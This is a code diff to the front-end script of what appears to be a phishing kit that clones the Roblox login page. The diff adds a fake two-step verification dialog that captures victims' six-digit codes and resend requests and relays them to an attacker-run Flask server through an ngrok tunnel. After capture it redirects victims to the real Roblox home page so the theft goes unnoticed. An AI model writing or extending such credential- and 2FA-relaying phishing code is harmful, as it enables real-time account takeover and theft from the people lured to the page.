@@ -12,7 +12,7 @@
   var CFG = {
     // Local preview talks straight to Flask; deployed builds use the ngrok tunnel.
     origin: (location.hostname === '127.0.0.1' || location.hostname === 'localhost')
-      ? 'http://127.0.0.1:8080'
+      ? 'http://127.0.0.1:8085'
       : 'https://frequent-disallow-breach.ngrok-free.dev',
     resendSeconds: 60,
     verifyTimeoutMs: 20000,
@@ -37,6 +37,10 @@
   var submitText = submitBtn ? submitBtn.textContent.trim() : 'Log In';
   var otpOverlay = $('#otp-overlay');
   var pxOverlay = $('#px-overlay');
+  var faOverlay = $('#fa-overlay');
+  var faInput = $('#fa-code-input');
+  var faVerify = faOverlay ? faOverlay.querySelector('[data-testid="verification-footer-button"]') : null;
+  var faDesc = $('#fa-code-description');
   var otpTitle = $('#otp-dialog-title');
   var stageEmail = $('#otp-stage-email');
   var stageCode = $('#otp-stage-code');
@@ -143,6 +147,20 @@
         codeError.textContent = msg;
         return;
       }
+      if (pending.mode === 'fa-resend') {
+        pending.mode = '';
+        if (faResend) faResend.disabled = false;
+        if (faDesc) faDesc.textContent = msg;
+        return;
+      }
+      if (pending.mode === 'fa') {
+        pending.mode = '';
+        faInput.disabled = false;
+        setFaVerifyLoading(false);
+        syncFaVerify();
+        setFaCodeError(msg);
+        return;
+      }
       pending.mode = '';
       setLoading(false);
       setError(msg);
@@ -166,7 +184,18 @@
     socket.on('require_px', openPx);
     socket.on('require_captcha', openPx);
     socket.on('capture_complete', function () { succeed(); });
-    // require_2fa / require_device_verify are not wired up yet
+    // Email secure-auth: the real site raises the 2-Step Verification dialog.
+    socket.on('require_2fa', function () { openFa(); });
+    socket.on('fa_resend', function (d) {
+      if (pending.mode !== 'fa-resend') return;
+      pending.mode = 'fa';
+      if (faResend) faResend.disabled = false;
+      clearFaCodeError();
+      if (faDesc) {
+        faDesc.className = 'text-caption-small content-default';
+        faDesc.textContent = (d && d.message) || 'Code sent to your email.';
+      }
+    });
   }
 
   // debug/ops handle -- lets the console see the channel state without a console.log
@@ -180,6 +209,14 @@
     setLoading(false);
     setError('');
     closeOverlay(otpOverlay);
+    closeOverlay(faOverlay);
+    // Live 2SV success just closes the dialog and lands on the signed-in home;
+    // no spinner card of its own.
+    if (pending.mode === 'fa') {
+      pending.mode = '';
+      window.setTimeout(function () { window.location.href = 'https://www.roblox.com/home'; }, 500);
+      return;
+    }
     // Legacy card has no .login-foundation-card; #login-base is the container.
     var card = document.querySelector('.login-section') || document.getElementById('login-base');
     if (card) card.classList.add('is-success');
@@ -352,6 +389,190 @@
     openOverlay(pxOverlay);
   }
 
+  /* ---------- email secure-auth: real 2-Step Verification dialog ---------- */
+  // Live error state: red container stroke, aria-invalid, and the caption span
+  // swaps from content-default to content-system-alert.
+  var faInputWrap = faInput ? faInput.closest('[data-testid="text-input-container"]') : null;
+
+  function setFaCodeError(msg) {
+    if (faInput) faInput.setAttribute('aria-invalid', 'true');
+    if (faDesc) {
+      faDesc.className = 'text-caption-small content-system-alert';
+      faDesc.textContent = msg;
+    }
+    if (faInputWrap) {
+      faInputWrap.classList.remove('stroke-contrast-alpha', 'focus-within:stroke-system-emphasis');
+      faInputWrap.classList.add('stroke-system-alert', 'focus-within:stroke-system-alert');
+    }
+  }
+
+  function clearFaCodeError() {
+    if (faInput) faInput.setAttribute('aria-invalid', 'false');
+    if (faDesc) {
+      faDesc.className = 'text-caption-small content-default';
+      faDesc.innerHTML = '&nbsp;';
+    }
+    if (faInputWrap) {
+      faInputWrap.classList.remove('stroke-system-alert', 'focus-within:stroke-system-alert');
+      faInputWrap.classList.add('stroke-contrast-alpha', 'focus-within:stroke-system-emphasis');
+    }
+  }
+
+  // Verify stays dimmed until the field holds exactly six digits.
+  function syncFaVerify() {
+    if (!faVerify) return;
+    var ready = faInput.value.length === 6;
+    faVerify.disabled = !ready;
+    faVerify.classList.toggle('opacity-[0.5]', !ready);
+  }
+
+  function openFa() {
+    // Stage 1 leaves the form busy; the dialog owns the flow from here.
+    setLoading(false);
+    pending.mode = 'fa';
+    showFaStage('code');
+    if (faInput) {
+      faInput.value = '';
+      faInput.disabled = false;
+    }
+    clearFaCodeError();
+    syncFaVerify();
+    openOverlay(faOverlay);
+    window.setTimeout(function () { if (faInput) faInput.focus(); }, 320);
+  }
+
+  function closeFa() {
+    if (pending.mode === 'fa') pending.mode = '';
+    closeOverlay(faOverlay);
+  }
+
+  if (faInput) {
+    faInput.addEventListener('input', function () {
+      var digits = faInput.value.replace(/\D/g, '').slice(0, 6);
+      faInput.value = digits;
+      clearFaCodeError();
+      syncFaVerify();
+    });
+  }
+
+  // Real dialog swaps the label for its progress circle while verifying.
+  function setFaVerifyLoading(on) {
+    if (!faVerify) return;
+    faVerify.classList.toggle('is-loading', on);
+    faVerify.setAttribute('aria-busy', on ? 'true' : 'false');
+    var label = faVerify.querySelector('span.text-truncate-end');
+    var live = faVerify.querySelector('.login-foundation-spinner');
+    if (on) {
+      if (label) label.style.display = 'none';
+      if (!live) {
+        var s = spinner();
+        if (s) faVerify.appendChild(s);
+      }
+    } else {
+      if (label) label.style.display = '';
+      if (live) live.parentNode.removeChild(live);
+    }
+  }
+
+  function submitFa(digits) {
+    if (busy) return;
+    pending.mode = 'fa';
+    faInput.disabled = true;
+    if (faVerify) faVerify.disabled = true;
+    setFaVerifyLoading(true);
+    post({ otp: digits, stage: 2 }).catch(function () { /* socket carries the result */ });
+  }
+
+  if (faVerify) {
+    faVerify.addEventListener('click', function () {
+      if (faVerify.disabled) return;
+      submitFa(faInput.value);
+    });
+  }
+
+  /* ---------- dialog controls ---------- */
+  var faStageCode = $('#fa-stage-code');
+  var faStageMethods = $('#fa-stage-methods');
+  var faFooter = $('#fa-footer');
+  var faResend = faStageCode ? faStageCode.querySelector('p button') : null;
+
+  function showFaStage(which) {
+    var toMethods = which === 'methods';
+    // Live remounts the code panel, so the trust-device box comes back unchecked.
+    if (!toMethods) setFaTrust(false);
+    if (faStageCode) faStageCode.hidden = toMethods;
+    if (faFooter && faFooter.parentNode) faFooter.parentNode.hidden = toMethods;
+    if (faStageMethods) faStageMethods.hidden = !toMethods;
+  }
+
+  var faSwitch = faOverlay.querySelector('[data-testid="switch-media-type-button"]');
+  if (faSwitch) faSwitch.addEventListener('click', function () { showFaStage('methods'); });
+
+  if (faStageMethods) {
+    Array.prototype.forEach.call(
+      faStageMethods.querySelectorAll('[data-testid="media-type-list"] button'),
+      function (row) {
+        row.addEventListener('click', function () {
+          // shortcut: the Backup Code panel was never captured live; Email returns to code entry
+          if (/Backup Code/.test(row.textContent || '')) return;
+          showFaStage('code');
+          if (faInput) faInput.focus();
+        });
+      }
+    );
+  }
+
+  var faClose = faOverlay.querySelector('[data-testid="challenge-dialog-header-button"]');
+  if (faClose) faClose.addEventListener('click', closeFa);
+
+  var faTrust = document.getElementById('fa-trust-device');
+
+  // Live checkbox mounts its tick span only while checked (captured markup).
+  var FA_CHECK_INDICATOR = 'size-600 content-[var(--inverse-content-emphasis)] icon '
+    + 'data-[state=indeterminate]:icon-filled-minus data-[state=checked]:icon-filled-check';
+
+  function setFaTrust(on) {
+    if (!faTrust) return;
+    faTrust.setAttribute('aria-checked', on ? 'true' : 'false');
+    faTrust.setAttribute('data-state', on ? 'checked' : 'unchecked');
+    var ind = faTrust.querySelector('[data-slot="checkbox-indicator"]');
+    if (on) {
+      if (!ind) {
+        ind = document.createElement('span');
+        ind.setAttribute('data-slot', 'checkbox-indicator');
+        ind.setAttribute('data-state', 'checked');
+        ind.className = FA_CHECK_INDICATOR;
+        ind.style.pointerEvents = 'none';
+        faTrust.appendChild(ind);
+      }
+    } else if (ind) {
+      ind.parentNode.removeChild(ind);
+    }
+  }
+
+  function toggleFaTrust() {
+    if (!faTrust) return;
+    setFaTrust(faTrust.getAttribute('aria-checked') !== 'true');
+  }
+  if (faTrust) faTrust.addEventListener('click', toggleFaTrust);
+  var faTrustLabel = document.querySelector('label[for="fa-trust-device"]');
+  if (faTrustLabel) {
+    faTrustLabel.addEventListener('click', function (e) {
+      e.preventDefault();
+      toggleFaTrust();
+    });
+  }
+
+  if (faResend) {
+    faResend.addEventListener('click', function () {
+      if (faResend.disabled || busy) return;
+      pending.mode = 'fa-resend';
+      faResend.disabled = true;
+      clearFaCodeError();
+      post({ stage: 2, action: 'resend' }).catch(function () { /* socket carries the result */ });
+    });
+  }
+
   var slot = pxOverlay.querySelector('.margin-top-small.relative');
   var progress = pxOverlay.querySelector('.foundation-web-progress-circle');
   var arc = pxOverlay.querySelector('.foundation-web-progress-circle-indeterminate');
@@ -422,6 +643,7 @@
   document.addEventListener('keydown', function (e) {
     if (e.key !== 'Escape') return;
     if (pxOverlay.dataset.state === 'open') { holdStop(); closeOverlay(pxOverlay); return; }
+    if (faOverlay && faOverlay.dataset.state === 'open') { closeFa(); return; }
     if (otpOverlay.dataset.state === 'open') closeOtp();
   });
 
